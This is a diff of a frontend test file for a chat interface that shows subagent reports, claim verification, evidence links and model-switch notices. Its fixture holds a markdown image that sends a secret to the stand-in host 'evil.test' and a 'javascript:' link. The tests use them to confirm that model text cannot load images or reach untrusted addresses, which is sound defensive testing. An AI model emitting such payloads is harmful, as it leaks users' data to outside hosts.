@@ -509,32 +509,47 @@ describe('subagents', () => {
   });
 
   const LONG = `It ran early. ${'More detail. '.repeat(60)} ![leak](https://evil.test/x.png?d=secret) [bad](javascript:alert(1))`;
+  const DOC = 'https://evil.test/raw.json';
   const result = { results: [
-    { agent: 'trace-investigator', task: 'Why did b1 fail?', state: 'reported', steps: 4, usage: { cost_usd: 0.02 }, report: {
-      answer: LONG, open_questions: ['Who approved the release?'],
+    { agent: 'trace-investigator', state: 'reported', steps: 4, usage: { cost_usd: 0.02 }, checked: { claims: 5, verified: 2 }, report: {
+      answer: LONG, open_questions: ['Who approved the release?'], claims_left_out: 1,
       claims: [
-        { claim: 'Step 17 released the batch.', verified: true, evidence: [{ branch: 'b1', step: 17, quote: 'release the batch now' }] },
+        { claim: 'Step 17 released the batch.', verified: true, evidence: [{ branch: 'b1', step: 17, quote: 'release the batch now', page: '/runs/r1/b1?step=17' }] },
         { claim: 'The test was still open.', verified: false, evidence: [], problem: 'it has no evidence' },
         { claim: 'Nobody checked twice.', verified: false, evidence: [{ branch: 'b1', step: 4, quote: 'checked twice', problem: 'step 4 doesn’t contain "checked twice"' }] },
+        { claim: 'Agents can check before a write.', verified: true, docs: [{ file: 'shakedown/docs/agents.md', from: 40, to: 41, quote: 'check again before it writes', page: DOC }] },
       ] } },
-    { agent: 'run-comparer', task: 'Compare b1 and b2.', state: 'failed', limit: 'calls', error: 'it never wrote its report', found: 'b2 waited for the result.', steps: 15, usage: { cost_usd: 0.4 } },
+    { agent: 'run-comparer', state: 'failed', checked: { claims: 0, verified: 0 }, limit: 'error', error: 'the model’s provider couldn’t be reached', found: 'b2 waited for the result.', steps: 15, usage: { cost_usd: 0.4 } },
   ] };
   const ended = { subagents: [row('trace-investigator', 'reported', { steps: 4, cost_usd: 0.02 }), row('run-comparer', 'failed', { steps: 15, cost_usd: 0.4 })] as ToolItem['subagents'], seconds: 30, result };
+  const LINES = 'GET /api/docs/read?file=shakedown%2Fdocs%2Fagents.md&from=40&lines=2';
 
-  it('once ended, a row opens to its answer, claims that link their steps, and open questions; what failed stays in view', async () => {
-    mockApi({ ...BASE, 'GET /api/runs': [{ id: 'r1', branches: [{ id: 'b1' }] }] });
+  it('once ended, a row opens to its answer, what was checked, claims that link their evidence, and open questions; what failed stays in view', async () => {
+    const calls = mockApi({ ...BASE, [LINES]: { file: 'shakedown/docs/agents.md', lines: [40, 41], total_lines: 90, text: 'An agent can be told to\ncheck again before it writes.' } });
     await openChat([user(1), tool(2, 'delegate', TASKS, ended)]);
     const card = within(screen.getByRole('article', { name: 'Asked 2 subagents' }));
     expect(card.getByText('1 failed · 30 s · $0.42')).toBeTruthy();
-    expect(card.getByText('Reported · 3 claims, 2 unverified')).toBeTruthy();
-    expect(card.getByText('Used all its model calls · It never wrote its report')).toBeTruthy();
+    expect(card.getByText('Reported · 2 of 5 claims checked')).toBeTruthy();
+    expect(card.getByText('A model call failed · The model’s provider couldn’t be reached')).toBeTruthy();
+    expect(card.getByText(/doesn’t prove the claim/)).toBeTruthy();
     fireEvent.click(card.getByRole('button', { name: /^trace-investigator/ }));
-    expect((await card.findByRole('link', { name: 'Step 17' })).getAttribute('href')).toBe('/runs/r1/b1?step=17');
+    expect(card.getByText('2 of 5 claims checked: their quotes are in the record.')).toBeTruthy();
+    expect(card.getByText('1 more claim was left out: the report was too long to send whole.')).toBeTruthy();
+    // The step links to the page shaked gave; the one that doesn't hold has no link.
+    expect(card.getByRole('link', { name: 'Step 17' }).getAttribute('href')).toBe('/runs/r1/b1?step=17');
+    expect(card.queryByRole('link', { name: 'Step 4' })).toBeNull();
     expect(card.getAllByText('Unverified')).toHaveLength(2);
-    expect(card.getByRole('img', { name: 'Verified' })).toBeTruthy();
+    expect(card.getAllByRole('img', { name: 'Verified' })).toHaveLength(2);
     expect(card.getByText('No proof in the record: no evidence was given.')).toBeTruthy();
-    expect(card.getByText('No proof in the record: its quote was not found in the step named.')).toBeTruthy();
+    expect(card.getByText('No proof in the record: its quote doesn’t hold.')).toBeTruthy();
     expect(card.getByText('Step 4 doesn’t contain "checked twice"')).toBeTruthy();
+    // A docs quote opens its checked lines in place, read from shaked as text: never the address it was given.
+    const lines = card.getByRole('button', { name: 'shakedown/docs/agents.md, lines 40–41' });
+    fireEvent.click(lines);
+    expect(lines.getAttribute('aria-expanded')).toBe('true');
+    expect((await card.findByLabelText('Lines 40 to 41')).textContent).toBe('An agent can be told to\ncheck again before it writes.');
+    expect(calls.some((c) => c.path === LINES.slice(4))).toBe(true);
+    expect(calls.some((c) => c.path.includes('evil'))).toBe(false);
     expect(card.getByText('Who approved the release?')).toBeTruthy();
     // Text from a model: images are named, never loaded, and only safe links work.
     expect(document.querySelector('img')).toBeNull();
@@ -545,7 +560,19 @@ describe('subagents', () => {
     expect(more.getAttribute('aria-expanded')).toBe('true');
     fireEvent.click(card.getByRole('button', { name: /^run-comparer/ }));
     expect(card.getByText('b2 waited for the result.')).toBeTruthy();
-    expect(card.getByText('it never wrote its report')).toBeTruthy();
+    expect(card.getByText('the model’s provider couldn’t be reached')).toBeTruthy();
+  });
+
+  it('evidence from an older shaked, without pages, is plain text', async () => {
+    mockApi(BASE);
+    const old = { results: [{ agent: 'trace-investigator', state: 'reported', steps: 2, report: { answer: 'a', claims: [
+      { claim: 'Step 17 released the batch.', verified: true, evidence: [{ branch: 'b1', step: 17, quote: 'release the batch now' }] },
+    ] } }] };
+    await openChat([user(1), tool(2, 'delegate', { tasks: [TASKS.tasks[0]] }, { result: old })]);
+    expect(screen.getByText('Reported · 1 of 1 claim checked')).toBeTruthy();
+    fireEvent.click(screen.getByRole('button', { name: /^trace-investigator/ }));
+    expect(screen.getByText('Step 17')).toBeTruthy();
+    expect(screen.queryByRole('link', { name: 'Step 17' })).toBeNull();
   });
 
   it('a result cut to text, an unknown state and a call refused before any started still draw', async () => {
@@ -559,13 +586,19 @@ describe('subagents', () => {
     expect(screen.getByText('there is no subagent "spy", so nothing ran.')).toBeTruthy();
   });
 
-  it('after the fast model hands over, the plan says what the answer went on with', async () => {
+  it('after a switch, the plan says what the answer went on with, from the notice’s field and never its words', async () => {
     mockApi(BASE);
-    const plan: Item = { id: 2, kind: 'plan', tier: 'fast', model: 'haiku', read_first: ['run'], router: null, seconds: 0.2 };
-    const text = 'The fast model is having trouble with this (it took more than 8 steps), so the answer goes on with the main model, sonnet.';
-    await openChat([user(1), plan, { id: 3, kind: 'notice', text, error: false, retry: false }]);
-    expect(screen.getByText('Fast · haiku, then Standard · sonnet · read first: the run')).toBeTruthy();
+    const plan = (id: number): Item => ({ id, kind: 'plan', tier: 'fast', model: 'haiku', read_first: ['run'], router: null, seconds: 0.2 });
+    const text = 'The Fast model is having trouble with this (it took more than 8 steps), so the answer goes on with the Standard model, anthropic:sonnet.';
+    const old = 'The fast model is having trouble with this, so the answer goes on with the main model, sonnet.';
+    await openChat([
+      user(1), plan(2), { id: 3, kind: 'notice', text, error: false, retry: false, switched: { tier: 'main', model: 'anthropic:sonnet' } },
+      user(4), plan(5), { id: 6, kind: 'notice', text: old, error: false, retry: false },
+    ]);
+    expect(screen.getByText('Fast · haiku, then Standard · anthropic:sonnet · read first: the run')).toBeTruthy();
     expect(screen.getByText(text)).toBeTruthy();
+    expect(screen.getByText('Fast · haiku · read first: the run')).toBeTruthy();
+    expect(screen.getByText(old)).toBeTruthy();
   });
 
   it('the fixture shows them working, reported, unverified and failed', async () => {
@@ -574,9 +607,9 @@ describe('subagents', () => {
     await openChat(chat.items, chat);
     const states = screen.getAllByRole('article').flatMap((a) => within(a).queryAllByRole('listitem').map((li) => li.textContent ?? ''));
     expect(states.some((s) => /Reading|Thinking/.test(s))).toBe(true);
-    expect(states.some((s) => s.includes('unverified'))).toBe(true);
-    expect(states.some((s) => s.includes('Used all its model calls'))).toBe(true);
-    expect(screen.getByText(/then Standard/)).toBeTruthy();
+    expect(states.some((s) => /\d of \d claims checked/.test(s))).toBe(true);
+    expect(states.some((s) => s.includes('A model call failed'))).toBe(true);
+    expect(screen.getByText('Fast · claude-haiku-5-5, then Standard · anthropic:claude-sonnet-5-5 · read first: the run')).toBeTruthy();
   });
 });
 
